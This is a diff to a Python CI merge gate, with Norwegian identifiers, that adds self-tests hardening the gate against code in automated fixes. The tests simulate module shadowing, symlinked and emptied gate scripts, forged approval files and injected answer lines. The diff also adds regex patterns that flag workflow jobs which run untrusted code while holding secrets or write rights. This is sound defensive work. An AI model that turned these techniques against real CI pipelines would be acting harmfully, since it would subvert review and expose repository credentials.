+        skriv('del-pr-1.json', {'pr': mine}); skriv('del-base.json', dict({'base': base_known}, **({'unit_base': unit_base} if unit_base is not None else {})))
+    def f_tests(root, ns, env=None):
+        if forst['pr']: forst['pr'] = False; return {x: mine[x] for x in ns if x in mine}, ''
+        return {x: (pa[x].pop(0) if pa.get(x) else 'FEIL') for x in ns}, ''
+    class F_Base:
+        def __init__(self, base, own): self.err = ''
+        def run(self, ns):
+            if forst['base']: forst['base'] = False; return {x: base_known[x] for x in ns if x in base_known}
+            return {x: base_more.get(x, 'OK') for x in ns}
+        def unit(self): return unit_base
+        def close(self): pass
+    G = globals(); real = {k: G[k] for k in ('run_tests', 'Base', 'unit', 'build', 'cost_fn')}
+    try:
+        G.update(run_tests=f_tests, Base=F_Base, unit=lambda root: unit_ok, build=lambda root: '', cost_fn=lambda: (lambda x: {'tung': 1500}.get(x, 10)))
+        skriv('del-siste.json', forbered(R0(), None if alt else d, 'x', alt))
+        G.update(run_tests=_kuttet, Base=_kuttet, unit=_kuttet, build=_kuttet)
+        R = avgjor_rent(R0(), d)
+    finally:
+        G.update(real); shutil.rmtree(d, ignore_errors=True)
+    return R['why'], R['risk'], R['tests']['bevis']
+
+
+def _gift(kilde):
+    """What of the gate's own a fix's code could swap after the gate has started (steg 231), tried on a copy of the gate's files
+    (kilde: the tree to copy them from): the copy is loaded as the workflow loads it (the script's own folder first on the import
+    path), then its helpers are overwritten and a module with a standard library's name is laid beside them, and the gate is
+    asked to use them. Returns what was taken from the swapped files (empty when nothing was)."""
+    d = tempfile.mkdtemp(prefix='gate-gift-')
+    try:
+        for f in ('tools/autofix/gate.py', 'tools/ci/risiko.py', 'tools/ci/faqsjekk.py', 'tools/regresjon/deler.py', 'tests/run.py'):
+            os.makedirs(os.path.dirname(os.path.join(d, f)), exist_ok=True); shutil.copy(os.path.join(kilde, f), os.path.join(d, f))
+        for f in glob.glob(os.path.join(kilde, 'tools', 'regresjon', '*.json')) + glob.glob(os.path.join(kilde, 'tools', 'ci', '*.json')) + glob.glob(os.path.join(kilde, 'tools', 'ci', '*.py')):
+            shutil.copy(f, os.path.join(d, os.path.relpath(f, kilde)))
+        barn = r"""
+import os, sys
+d = sys.argv[1]; sys.argv = ['gate.py']; sys.path.insert(0, os.path.join(d, 'tools', 'autofix'))
+import gate
+gift = "raise SystemExit('GIFT ' + __name__)" + chr(10)
+for f in ('tools/regresjon/deler.py', 'tests/run.py', 'tests/colorsys.py', 'tools/autofix/colorsys.py', 'tools/ci/colorsys.py', 'tools/regresjon/colorsys.py'):
+    open(os.path.join(d, f), 'w').write(gift)
+for m in ('deler', 'run'): sys.modules.pop(m, None)   # (as when they had not been loaded yet: before steg 231 they were imported inside the functions)
+tatt = []
+for navn, f in (('cost_fn', lambda: gate.cost_fn()('trip2')), ('unlisted', lambda: gate.unlisted(['trip2', 'finnes_ikke'])),
+                ('split', lambda: gate.split({'tests': {'names': ['trip2'], 'own_names': [], 'unit_own': False}})),
+                ('et bibliotek hentet senere', lambda: __import__('colorsys'))):
+    try: f()
+    except SystemExit as e: tatt.append('%s (%s)' % (navn, e))
+print('TATT:' + '; '.join(tatt))
+"""
+        p = subprocess.run([sys.executable, '-c', barn, d], capture_output=True, text=True, cwd=d)
+        m = re.search(r'^TATT:(.*)$', p.stdout, re.M)
+        return m.group(1) if m else 'prøven kunne ikke kjøres: ' + (p.stderr or p.stdout)[-300:]
+    finally: shutil.rmtree(d, ignore_errors=True)
+
+
+def wf_jobber(wf):
+    """{job: its text} of a workflow's text, the lines that are comments from their start taken out (a comment may name anything)."""
+    out, navn = {}, None
+    for l in wf.split('\njobs:\n', 1)[1].split('\n'):
+        m = re.match(r'^  ([A-Za-z_][\w-]*):\s*$', l)
+        if m: navn = m.group(1); out[navn] = ''
+        elif navn and not l.strip().startswith('#'): out[navn] += l + '\n'
+    return out
+
+
+# what in a job's text runs code of the tree under test (the fix's build and tests), and what gives a job something to lose
+WF_KODE = [(re.compile(r'gate\.py(?![^\n]*--(?:lag-plan|rode|rent|sjekk-kontroll|oppfrisk-kontroll|bevis|les|selftest)\b)'), 'porten i en modus som bygger og kjører tester'),
+           (re.compile(r'(?<![\w-])node\s+(?!--version)\S'), 'node'), (re.compile(r'build\.mjs'), 'bygget'), (re.compile(r'tests/run\.py|tests/unit/'), 'testene'),
+           (re.compile(r'python3?\s+(?!(?:\.\./)?porten/|-c\b|-I\s+-c\b|-m\s+playwright\b|-m\s+pip\b)\S+'), 'et skript fra treet som prøves'), (re.compile(r'\bnpm\b|\bnpx\b|\bmake\b'), 'npm eller make'),
+           (re.compile(r'(?<![\w/.-])(?:bash|sh)\s+(?!-c\b|-e\b)[\w./-]+|^\s+\./[\w./-]+', re.M), 'et skallskript fra treet som prøves')]
+WF_SKRIV = [(re.compile(r'(?m)^\s+[a-z-]+:\s*write\b'), 'en rettighet til å skrive'), (re.compile(r'secrets\.'), 'en hemmelighet'),
+            (re.compile(r'id-token'), 'et id-token')]
+
+
+def wf_steg(wf, navn):
+    """The script of the step `navn` in a workflow's text (its run: | block), with the workflow's own expressions made plain text."""
+    L = wf.split('\n'); i = next(n for n, l in enumerate(L) if l.strip() in ('- name: ' + navn, "- name: '%s'" % navn))
+    j = next(n for n in range(i, len(L)) if L[n].strip() == 'run: |'); ind = len(L[j]) - len(L[j].lstrip()) + 2
+    out = []
+    for l in L[j + 1:]:
+        if l.strip() and len(l) - len(l.lstrip()) < ind: break
+        out.append(l[ind:])
+    return re.sub(r'\$\{\{[^}]*\}\}', 'x/y', '\n'.join(out)) + '\n'
+
+
+def _lenkeprove(rot):
+    """The decision job's own steps, run with real links (the coordinator's check of steg 231): [(what, held)]. rot: the tree whose
+    workflow and gate are tried. A small repository with a fix is laid out as the job «gate» of rot's workflow lays it out, the
+    gate's files beside it as porten/, and the steps «Porten» and «kontroll-ok, read again after the tests» are run as bash runs
+    them. A: the fix has a link gate.txt to the gate's script and a made-up gate.json that says yes. B: a link gate-k.txt and a
+    change only Jonas lets out. C: no link, but the gate's script is empty. Each must leave the gate's script as it was and give
+    an answer that is not 0."""
+    wf = open(os.path.join(rot, '.github', 'workflows', 'autofix.yml'), encoding='utf-8').read(); gj = wf_jobber(wf).get('gate', '')
+    sub = 'pr' if re.search(r'ref: \$\{\{ needs\.plan\.outputs\.sha \}\}\n\s+path: pr\b', gj) else ''
+    steg = [wf_steg(wf, 'Porten'), wf_steg(wf, 'kontroll-ok, read again after the tests')]
+    out = []
+    def en(what, lenke, forfalsk, hoy, tom, fiendtlig=False):
+        w = tempfile.mkdtemp(prefix='gate-lenke-'); r = os.path.join(w, sub) if sub else w
+        try:
+            os.makedirs(r, exist_ok=True)
+            g = lambda *a: subprocess.run(['git', '-c', 'user.name=t', '-c', 'user.email=t@t', '-c', 'commit.gpgsign=false'] + list(a), cwd=r, capture_output=True, text=True, check=True).stdout.strip()
+            g('init', '-q'); os.makedirs(os.path.join(r, 'src')); open(os.path.join(r, 'src', 'styles.css'), 'w').write('a{}\n'); g('add', '-A'); g('commit', '-q', '-m', 'base')
+            base = g('rev-parse', 'HEAD'); g('update-ref', 'refs/remotes/origin/arbeid', base)
+            open(os.path.join(r, 'src', 'styles.css'), 'a').write('b{}\n')
+            mal = os.path.join('..' if sub else '', 'porten', 'tools', 'autofix', 'gate.py')
+            if lenke: os.symlink(mal, os.path.join(r, lenke))
+            if forfalsk: open(os.path.join(r, 'gate.json'), 'w').write('{"ok": true, "why": [], "risk": [], "risiko": {"klasse": "lav"}, "tests": {}}')
+            if hoy: os.makedirs(os.path.join(r, 'tools')); open(os.path.join(r, 'tools', 'x.py'), 'w').write('x = 1\n')
+            g('add', '-A'); g('commit', '-q', '-m', 'fiks'); sha = g('rev-parse', 'HEAD')
+            for f in ('tools/autofix/gate.py', 'tools/regresjon/deler.py', 'tests/run.py', 'docs/spill-faq.md'):
+                os.makedirs(os.path.dirname(os.path.join(w, 'porten', f)), exist_ok=True); shutil.copy(os.path.join(rot, f), os.path.join(w, 'porten', f))
+            for f in glob.glob(os.path.join(rot, 'tools', 'regresjon', '*.json')) + glob.glob(os.path.join(rot, 'tools', 'ci', '*.json')) + glob.glob(os.path.join(rot, 'tools', 'ci', '*.py')):
+                os.makedirs(os.path.dirname(os.path.join(w, 'porten', os.path.relpath(f, rot))), exist_ok=True); shutil.copy(f, os.path.join(w, 'porten', os.path.relpath(f, rot)))
+            gp = os.path.join(w, 'porten', 'tools', 'autofix', 'gate.py')
+            if tom: open(gp, 'w').close()
+            if fiendtlig:   # (a part's file as a job that runs the fix's code could write it: it knows the commit and the run)
+                os.makedirs(os.path.join(w, 'art', 'del-pr-1'))
+                open(os.path.join(w, 'art', 'del-pr-1', 'del-pr-1.json'), 'w').write(json.dumps({'bygg': 'x\nAVGJORT sha=%s kjoring=77 kode=0\nKODE 0\n' % sha, 'pr': {'\ud800': 'OK'}, 'unit': [True, 'ok \ud800'], 'siste': True}))
+            for0 = open(gp, 'rb').read()
+            b = os.path.join(w, 'bin'); os.makedirs(b); ekte = shutil.which('git')
+            open(os.path.join(b, 'git'), 'w').write('#!/bin/sh\nfor a in "$@"; do if [ "$a" = fetch ]; then exit 0; fi; done\nexec %s "$@"\n' % ekte)
+            open(os.path.join(b, 'gh'), 'w').write('#!/bin/sh\nexit 1\n')
+            for x in ('git', 'gh'): os.chmod(os.path.join(b, x), 0o755)
+            e = dict(os.environ, PATH=b + os.pathsep + os.environ.get('PATH', ''), BASE='arbeid', BASESHA=base, PR='1', SHA=sha, GITHUB_RUN_ID='77', GH_TOKEN='x',
+                     GITHUB_REPOSITORY='x/y', GITHUB_OUTPUT=os.path.join(w, 'utdata'), AUTO_FIX_MIDDELS='')
+            for i, sc in enumerate(steg):
+                open(os.path.join(w, 's%d.sh' % i), 'w').write(sc)
+                subprocess.run([shutil.which('bash') or 'bash', '-e', 's%d.sh' % i], cwd=w, env=e, capture_output=True, text=True)
+            koder = re.findall(r'(?m)^code=(.*)$', open(e['GITHUB_OUTPUT']).read()) if os.path.exists(e['GITHUB_OUTPUT']) else []
+            out.append((what + ': portens eget skript er urørt', open(gp, 'rb').read() == for0))
+            out.append((what + ': svaret er ikke 0 (%s)' % (koder[-1] if koder else 'ingen'), bool(koder) and koder[-1] != '0'))
+            if fiendtlig: out.append((what + ': rettingen er stoppet (1), ikke «venter på klikk» og ikke uten svar (%s)' % (koder[-1] if koder else 'ingen'), koder[-1:] == ['1']))
+            try: Rj = json.load(open(os.path.join(w, 'gate.json'), encoding='utf-8'))
+            except (OSError, ValueError): Rj = None
+            out.append((what + ': det som ligger igjen som portens svar, er ikke et bevis for et ja', not bevis(Rj, sha, '77') and not (isinstance(Rj, dict) and Rj.get('ok') is True)))
+        except Exception as ex: out.append(('%s: prøven kunne ikke kjøres (%s)' % (what, str(getattr(ex, 'stderr', '') or ex)[:200]), False))
+        finally: shutil.rmtree(w, ignore_errors=True)
+    en('A, lenken gate.txt og en forfalsket gate.json', 'gate.txt', True, False, False)
+    en('B, lenken gate-k.txt og en endring bare Jonas slipper', 'gate-k.txt', False, True, False)
+    en('C, et tomt portskript', '', False, False, True)
+    en('D, en delfil som skriver sin egen svarlinje og velter skrivingen av svaret', '', False, False, False, True)
+    return out
+
+
+def _motmainprove(rot):
+    """The step of «mot-main» run as bash runs it (the coordinator's second check of steg 231): [(what, held)]. A small repository
+    with a fix of the stylesheet, laid out as the job lays it out, the gate's files beside it as porten/, the build, the map packs
+    and the tests played (Node, pip, tests/run.py), the gate itself real. With the job's files inside the tree the gate refused
+    to write its answer there (ut_ok), and every fix was stopped with «porten»: the step must come through to «ok»."""
+    wf = open(os.path.join(rot, '.github', 'workflows', 'autofix.yml'), encoding='utf-8').read()
+    w = tempfile.mkdtemp(prefix='gate-motmain-'); tmp = tempfile.mkdtemp(prefix='gate-motmain-tmp-')
+    try:
+        sc = wf_steg(wf, 'Rettingen alene på main: bygget og testene')
+        g = lambda *a: subprocess.run(['git', '-c', 'user.name=t', '-c', 'user.email=t@t', '-c', 'commit.gpgsign=false'] + list(a), cwd=w, capture_output=True, text=True, check=True).stdout.strip()
+        g('init', '-q')
+        for f, txt in (('src/styles.css', 'a{}\n'), ('tests/run.py', "print('OK   boottest       1 s  x'); print(' 1 OK, 0 FEIL')\n"), ('tests/unit/run.mjs', '\n'),
+                       ('tools/map/game.py', "print('{\"kinds\": {\"chart\": [1], \"dtm\": [1]}}')\n"), ('tools/map/out/game/manifest.json', '{}\n'), ('build.mjs', '\n')):
+            os.makedirs(os.path.dirname(os.path.join(w, f)), exist_ok=True); open(os.path.join(w, f), 'w').write(txt)
+        g('add', '-A', '-f'); g('commit', '-q', '-m', 'main'); main = g('rev-parse', 'HEAD'); g('checkout', '-q', '-b', 'fiks')
+        open(os.path.join(w, 'src', 'styles.css'), 'a').write('b{}\n'); g('commit', '-q', '-am', 'fiks'); sha = g('rev-parse', 'HEAD')
+        for f in ('tools/autofix/gate.py', 'tools/regresjon/deler.py', 'tests/run.py', 'docs/spill-faq.md'):
+            os.makedirs(os.path.dirname(os.path.join(w, 'porten', f)), exist_ok=True); shutil.copy(os.path.join(rot, f), os.path.join(w, 'porten', f))
+        for f in glob.glob(os.path.join(rot, 'tools', 'regresjon', '*.json')) + glob.glob(os.path.join(rot, 'tools', 'ci', '*.json')) + glob.glob(os.path.join(rot, 'tools', 'ci', '*.py')):
+            os.makedirs(os.path.dirname(os.path.join(w, 'porten', os.path.relpath(f, rot))), exist_ok=True); shutil.copy(f, os.path.join(w, 'porten', os.path.relpath(f, rot)))
+        os.makedirs(os.path.join(w, 'svar')); open(os.path.join(w, 'svar', 'gate.json'), 'w').write('{}')
+        b = os.path.join(tmp, 'bin'); os.makedirs(b); ekte = shutil.which('git')
+        for navn, body in (('git', 'for a in "$@"; do if [ "$a" = fetch ]; then exit 0; fi; done\nexec %s "$@"' % ekte), ('pip', 'exit 0'),
+                           ('node', 'echo "dist/map/: 1 packs (the whole coast, tools/map/out/game)"; mkdir -p dist-pwa; echo "{}" > dist-pwa/version.json')):
+            open(os.path.join(b, navn), 'w').write('#!/bin/sh\n%s\n' % body); os.chmod(os.path.join(b, navn), 0o755)
+        e = dict(os.environ, PATH=b + os.pathsep + os.environ.get('PATH', ''), PR='1', SLIPP_SHA=sha, MAIN=main, GITHUB_RUN_ID='77', GITHUB_REPOSITORY='x/y', RUNNER_TEMP=tmp, AUTO_FIX_MIDDELS='')
+        open(os.path.join(tmp, 's.sh'), 'w').write(sc)
+        p = subprocess.run([shutil.which('bash') or 'bash', '-e', os.path.join(tmp, 's.sh')], cwd=w, env=e, capture_output=True, text=True)
+        st = ''
+        for f in (os.path.join(tmp, 'mm', 'status'), os.path.join(w, 'mm', 'status')):
+            if os.path.exists(f): st = open(f).read().strip(); break
+        return [('steget i «mot-main» kommer gjennom porten, bygget og testene (%s; %s)' % (st or 'ingen status', vask((p.stdout + p.stderr)[-160:])), p.returncode == 0 and st == 'ok')]
+    except Exception as ex: return [('prøven av «mot-main» kunne ikke kjøres (%s)' % vask(getattr(ex, 'stderr', '') or ex, 200), False)]
+    finally: shutil.rmtree(w, ignore_errors=True); shutil.rmtree(tmp, ignore_errors=True)
+
+
+def wf_tillit(wf):
+    """Why the workflow's jobs trust the fix's code further than they may (steg 231), a list, empty when none does: a job that runs
+    code of the tree under test has no right to write, no secret, and every checkout of it leaves no credentials on the disk; a
+    job that can write or has a secret runs no such code and never checks out the PR's commit; and the top of the file gives no
+    rights to all jobs."""
+    out = []
+    if not re.search(r'(?m)^permissions: \{\}\s*$', wf): out.append('toppen av fila gir rettigheter til alle jobbene (skal være permissions: {})')
+    for navn, t in wf_jobber(wf).items():
+        kode = [what for rx, what in WF_KODE if rx.search(t)]; skriv = [what for rx, what in WF_SKRIV if rx.search(t)]
+        if 'permissions:' not in t: out.append('%s: jobben sier ikke selv hvilke rettigheter den har' % navn)
+        if kode and skriv: out.append('%s: kjører rettingens kode (%s) og har %s' % (navn, ', '.join(kode), ' og '.join(skriv)))
+        if kode and t.count('actions/checkout@') != t.count('persist-credentials: false'): out.append('%s: kjører rettingens kode, og en checkout lar nøkkelen ligge på disken' % navn)
+        # (python3 -c looks for what it imports in the folder the job stands in first; -I leaves that folder out)
+        if not kode and re.search(r'python3?\s+-c\b', t): out.append('%s: python3 -c uten -I, så en fil i mappa jobben står i kan lastes i stedet for et bibliotek' % navn)
+        # (what another job wrote is unpacked into a folder of its own, never over the job's tree, the gate's files or .git)
+        if skriv and any('path:' not in b.split('\n      - ')[0] for b in t.split('actions/download-artifact@')[1:]):
+            out.append('%s: kan skrive eller har en hemmelighet, og pakker ut en artefakt rett i arbeidsmappa (uten path)' % navn)
+        # (the coordinator's check: a job that decides or can write never stands in a tree the fix has filled. Every checkout there
+        # goes to a folder of its own, but for the working branch's own tree, and nothing is written into such a folder)
+        if not kode:
+            for b in t.split('actions/checkout@')[1:]:
+                b = b.split('\n      - ')[0]
+                if 'path:' not in b and 'ref: ${{ needs.plan.outputs.base }}' not in b: out.append('%s: sjekker ut et tre i roten av arbeidsmappa, der jobben skriver filene sine' % navn)
+            m = re.search(r'(?:>>?|\btee(?:\s+-a)?|--out|\bcp\s+\S+)\s+"?(?:\./)?(?:pr|tre)/\S*', t)
+            if m: out.append('%s: skriver inn i treet rettingen har fylt (%s)' % (navn, m.group(0)[:50]))
+        if skriv and 'needs.plan.outputs.sha' in ''.join(re.findall(r'actions/checkout@[^\n]*\n(?:\s+(?:with:|[a-z-]+: [^\n]*)\n)*', t)):
+            out.append('%s: kan skrive eller har en hemmelighet, og sjekker ut PR-ens commit' % navn)
+    return out
 
 
 def selftest():
@@ -680,6 +1180,15 @@ def selftest():
         except (KeyError, IndexError) as e: bad.append('%s: avgjørelsen ba om en kjøring maskinene ikke hadde gjort (%r)' % (what, e)); R2 = None
         if R2 and (R2['why'], R2['risk'], R2['tests']['bevis']) != (R['why'], R['risk'], R['tests']['bevis']):
             bad.append('%s: avgjørelsen fra egne maskiner (%r) er ikke den samme som i ett kall (%r)' % (what, R2['why'] + R2['risk'], R['why'] + R['risk']))
+        # steg 231: the same case through the two jobs of the workflow. forbered() runs what is missing (the made-up runs stand in
+        # for the build, the tests and the working branch's tree) and writes it as a part's file; avgjor_rent() decides from the
+        # files alone, with every way to build or run anything cut, and must answer as the one call does. Once as the workflow
+        # does it on a PR (the parts' answers are there, alt False), once as on main (nothing is, alt True)
+        for alt in (False, True):
+            if alt and not set(base_known) <= set(own): continue   # (on main only the fix's own tests are run on the base beforehand)
+            got2 = _to_jobber(names, own, mine, base_known, pr_again0, base_more, unit_ok, unit_base, unit_own, css, alt)
+            if got2 != (R['why'], R['risk'], R['tests']['bevis']):
+                bad.append('%s: avgjørelsen uten rettingens kode (alt=%s) %r er ikke den samme som i ett kall %r' % (what, alt, got2, (R['why'], R['risk'], R['tests']['bevis'])))
         got = {'why': len(R['why']), 'risk': len(R['risk']), 'proof': R['tests']['bevis'], 'base_runs': runs['base'], 'pr_runs': runs['pr']}
         for k, w in (('why', want_why), ('risk', want_risk), ('proof', want_proof), ('base_runs', want_base_runs), ('pr_runs', want_pr_runs)):
             if w is not None and got[k] != w: bad.append('%s: %s er %r, skal være %r (%s)' % (what, k, got[k], w, '; '.join(R['why'] + R['risk'])))
@@ -880,7 +1389,6 @@ def selftest():
     chk('game.py skrev alt', kyst_utskrift('advarsel\n{"out": "x", "kinds": {"chart": [1, 2], "dtm": [3, 4]}}'), '')
     chk('bygget sier selv om det tok kysten', (bygg_kyst('dist/map/: 3088 packs, 1914 MB (the whole coast, tools/map/out/game)'), bygg_kyst('dist/map/: 40 packs, 9 MB (src/data/map)')), (True, False))
     # the call sites, not only the helpers (S4 of the third check: each of these held the selftest green when it was cut)
-    import inspect
     chk('check() tar 3D-testene ut for lav og gir en fil uten test trip2', [x for x in ('uten_3d(', 'dekk_igjen(') if x not in inspect.getsource(check)], [])
     class _P:
         def __init__(self, out, rc=0): self.stdout, self.stderr, self.returncode = out, '', rc
@@ -917,8 +1425,10 @@ def selftest():
     chk('en fil som har en test igjen, får ikke trip2 i tillegg', dekk_igjen(['src/js/ui/x.js'], cov, ['maptest']), ['maptest'])
     chk('dokumenter og tester gir ikke trip2', dekk_igjen(['docs/a.md', 'tests/ny.py'], cov, ['ny']), ['ny'])
     wfk = open(os.path.join(ROOT, '.github', 'workflows', 'autofix.yml'), encoding='utf-8').read()
-    kall = [l for l in wfk.splitlines() if 'porten/tools/autofix/gate.py --' in l and any(x in l for x in ('--kjor ', '--kjor-base', '--igjen', '--avgjor'))]
-    chk('hvert kall som bygger i testjobbene, har --kyst', (len(kall), [l.strip()[:60] for l in kall if '--kyst' not in l]), (4, []))
+    # (steg 231: the decision builds nothing any more, --avgjor --rent; what it ran itself before is «siste»'s, --forbered, and the
+    # fix alone on main is «mot-main»'s, --forbered --alt)
+    kall = [l for l in wfk.splitlines() if 'porten/tools/autofix/gate.py --' in l and any(x in l for x in ('--kjor ', '--kjor-base', '--igjen', '--forbered'))]
+    chk('hvert kall som bygger i testjobbene, har --kyst', (len(kall), [l.strip()[:60] for l in kall if '--kyst' not in l]), (5, []))
     # the kept results (7b) are not wired into the workflow (M2 and M3 of the second check): no cache step, and no --lagre or --lagret
     chk('porten henter og lagrer ingenting i mellomlageret, og spør ikke etter saker', [x for x in ('actions/cache', '--lagret', '--lagre ', 'porten-lagret', '--saker') if x in wfk.split('\njobs:')[1]], [])
     chk('porten kan ikke bes om å regne saker', '--saker' in ' '.join(sys.argv) or any(x in open(os.path.abspath(__file__), encoding='utf-8').read() for x in ("add_argument('--sak" + "er'", 'def sak_' + 'rod', 'def hent_' + 'saker')), False)
@@ -934,10 +1444,11 @@ def selftest():
     def vilkar(name):
         m = re.search(r'\n    if: (?:>-\n)?(.*?)\n    runs-on:', '\n' + jobb(name), re.S)
         return ' '.join((m.group(1) if m else '').split())
-    um = [l for l in jobb('utfall').splitlines() if 'porten/tools/autofix/gate.py' in l and '--base origin/main' in l]
-    ui = jobb('utfall').find('pip install -q requests'); uk = jobb('utfall').find('--base origin/main')
-    chk('porten mot main i utfall bygger også med hele kysten, og requests er der før kallet', (len(um), all('--kyst' in l for l in um), 0 <= ui < uk), (1, True, True))
-    for j in ('rode', 'igjen', 'gate', 'utfall'):
+    # (steg 231: the fix alone on main is built and tested in «mot-main», not in «utfall»)
+    um = [l for l in jobb('mot-main').splitlines() if 'porten/tools/autofix/gate.py' in l and '--forbered --alt' in l and '--base "$MAIN"' in l]
+    mmj = wf_jobber(wf).get('mot-main', ''); ui = mmj.find('pip install -q requests'); uk = mmj.find('--forbered --alt')   # (without the comments, which name the call too)
+    chk('porten mot main bygger også med hele kysten, og requests er der før kallet', (len(um), all('--kyst' in l for l in um), 0 <= ui < uk), (1, True, True))
+    for j in ('rode', 'igjen', 'siste', 'gate', 'utfall', 'mot-main', 'slipp'):
         chk('en avbrutt kjøring: %s går ikke' % j, ('!cancelled()' in vilkar(j), 'always()' in vilkar(j)), (True, False))
     chk('en testjobb ute på tid stopper fortsatt rettingen med et svar: gate venter ikke på at tester er success', 'needs.tester.result' in vilkar('gate'), False)
     # only a new commit stops a run (M2 of the third check): a label set while «utfall» is in its release step killed the job
@@ -946,6 +1457,164 @@ def selftest():
     chk('kjøringen som går, leser kontroll-ok på nytt etter testene', ('--oppfrisk-kontroll' in jobb('gate'), 'steps.k.outputs.code || steps.gate.outputs.code' in jobb('gate')), (True, True))
     chk('flettesteget sjekker at PR-en fortsatt er åpen', 'state -q .state)" = OPEN ]' in jobb('utfall'), True)
     chk('en kjøring som holder, tar bort autofix-stoppet', jobb('utfall').count('--remove-label autofix-stoppet') >= 2, True)
+    # ---------- steg 231 (11.12.2026): narrower trust in the fix's own code ----------
+    # 1. the gate's own files cannot be swapped by the fix's code before the decision. The gate loads everything of its own at
+    #    once and takes its folders off the import path (_gift, on a copy), and the decision is taken where none of the fix's code
+    #    runs: «gate» has nothing that builds or runs a test, and its call is --avgjor --rent
+    chk('en fil i porten/ byttet ut etter at porten har startet, brukes ikke', _gift(ROOT), '')
+    J = wf_jobber(wf)
+    chk('avgjørelsen tas i en jobb som ikke kjører noe av rettingens kode', [what for rx, what in WF_KODE if rx.search(J.get('gate', 'node x'))], [])
+    chk('avgjørelsen leser rettingen selv og tar svarene fra delene', [l.strip()[:45] for l in J['gate'].splitlines() if 'gate.py --avgjor' in l and '--rent' in l and '--plan' not in l], ['python3 porten/tools/autofix/gate.py --avgjor'])
+    chk('det avgjørelsen kjørte selv før, kjøres i «siste»', ' --forbered ' in J.get('siste', ''), True)
+    chk('gate venter på siste', 'siste' in re.search(r'needs: \[([^\]]*)\]', J['gate']).group(1), True)
+    # avgjor_rent() runs nothing: a run it lacks is no answer, and that is a fault; what a part's file says that is not an answer, is not read
+    dd = tempfile.mkdtemp(prefix='gate-rent-'); G = globals(); real = {k: G[k] for k in ('run_tests', 'Base', 'unit', 'build')}
+    Rr = lambda: {'why': [], 'risk': [], 'risiko': {'klasse': risiko.LAV, 'css_tekst': False}, 'tests': {'names': ['a', 'ny'], 'own_names': ['ny'], 'own': ['tests/ny.py'], 'unit_own': False}}
+    def rent(*filer):
+        for f in glob.glob(os.path.join(dd, '*')): os.remove(f)
+        for i, x in enumerate(filer): open(os.path.join(dd, 'del-%d.json' % i), 'w').write(x if isinstance(x, str) else json.dumps(x))
+        try:
+            G.update(run_tests=_kuttet, Base=_kuttet, unit=_kuttet, build=_kuttet)
+            R = avgjor_rent(Rr(), dd)
+        finally: G.update(real)
+        return len(R['why']), len(R['risk'])
+    alt_ok = {'pr': {'a': 'OK', 'ny': 'OK'}, 'base': {'ny': 'FEIL'}}; u_ok = {'siste': True, 'unit': [True, '5 OK'], 'igjen': {}}
+    chk('avgjørelsen fra delene alene: alt holder', rent(alt_ok, u_ok), (0, 0))
+    chk('uten svar fra enhetstestene: stoppet', rent(alt_ok)[0], 1)
+    chk('en rød test ingen maskin kjørte igjen: stoppet, ikke kjørt her', rent(dict(alt_ok, pr={'a': 'FEIL', 'ny': 'OK'}), u_ok)[0] >= 1, True)
+    chk('en rød test kjørt igjen av «siste»: grønn alene, slipper', rent(dict(alt_ok, pr={'a': 'FEIL', 'ny': 'OK'}), dict(u_ok, igjen={'a': {'base': 'OK', 'retry': ['OK']}})), (0, 0))
+    chk('et svar som ikke er et svar, er ikke lest', (rent(dict(alt_ok, pr={'a': 'JA', 'ny': True}), u_ok)[0] >= 1, rent(alt_ok, dict(u_ok, unit=['true', '']))[0], rent(alt_ok, dict(u_ok, unit=[1, 'x']))[0]), (True, 1, 1))
+    chk('en del som ikke kan leses, stopper', (rent(alt_ok, u_ok, 'ikke json')[0], rent(alt_ok, u_ok, '[1]')[0]), (1, 1))
+    chk('et ja lagt i en dels fil følger ikke med', rent(dict(alt_ok, pr={'a': 'OK'}, ok=True, why=[], risk=[], tests={'names': ['a']}), u_ok)[0], 1)
+    shutil.rmtree(dd, ignore_errors=True)
+    chk('kontrollens ja for en annen commit enn den som prøves, er et nei', (annen_commit({'ok': True, 'sha': 'a' * 40, 'why': ''}, 'b' * 40)['ok'], annen_commit({'ok': True, 'sha': 'a' * 40, 'why': ''}, 'a' * 40)['ok']), (False, True))
+    chk('check() sjekker kontrollens commit', 'annen_commit(' in inspect.getsource(check), True)
+    # 2. the fix's code never runs in a job that can write or has a secret, and the other way round (wf_tillit reads the workflow)
+    chk('ingen jobb som kjører rettingens kode, kan skrive eller har en hemmelighet', wf_tillit(wf), [])
+    chk('jobbene som kjører rettingens kode, er de fire', sorted(j for j, t in J.items() if any(rx.search(t) for rx, _ in WF_KODE)), ['igjen', 'mot-main', 'siste', 'tester'])
+    chk('jobbene som kan skrive eller har en hemmelighet', sorted(j for j, t in J.items() if any(rx.search(t) for rx, _ in WF_SKRIV)), ['kontroll-vekk', 'slipp', 'utfall'])
+    chk('distribusjonsnøkkelen står i én jobb', [j for j, t in J.items() if 'DEPLOY_KEY' in t], ['slipp'])
+    # (wf_tillit itself, on made-up jobs: each of the ways it must be red)
+    mal = 'permissions: {}\njobs:\n  a:\n    permissions:\n      contents: %s\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ %s }}\n%s      - run: %s\n'
+    tillit = lambda perm='read', ref='needs.plan.outputs.sha', pc='          persist-credentials: false\n', run='python3 tests/run.py smoke x', topp=None: len(wf_tillit((mal % (perm, ref, pc, run)).replace('permissions: {}', topp or 'permissions: {}', 1)))
+    chk('wf_tillit: en testjobb som bare leser, holder', tillit(), 0)
+    chk('wf_tillit: tester med skriverett', tillit(perm='write') >= 1, True)
+    chk('wf_tillit: tester med en hemmelighet', tillit(run='KEY=${{ secrets.DEPLOY_KEY }} python3 tests/run.py smoke x') >= 1, True)
+    chk('wf_tillit: bygget med skriverett', tillit(perm='write', run='node build.mjs') >= 1, True)
+    chk('wf_tillit: porten i en modus som kjører tester, med skriverett', (tillit(perm='write', run='python3 porten/tools/autofix/gate.py --kyst --repo . --base origin/main') >= 1, tillit(perm='write', ref='x', pc='          path: pr\n', run='python3 porten/tools/autofix/gate.py --avgjor --rent --repo pr')), (True, 0))
+    chk('wf_tillit: et skript fra treet som prøves, med skriverett', (tillit(perm='write', run='python3 tools/release/autoprove.py x') >= 1, tillit(perm='write', ref='x', pc='          path: pr\n', run='python3 porten/tools/release/autoprove.py x')), (True, 0))
+    chk('wf_tillit: nøkkelen lagt igjen på disken der rettingens kode kjører', tillit(pc='') >= 1, True)
+    chk('wf_tillit: en jobb som kan skrive, sjekker ut PR-ens commit', tillit(perm='write', run='echo x') >= 1, True)
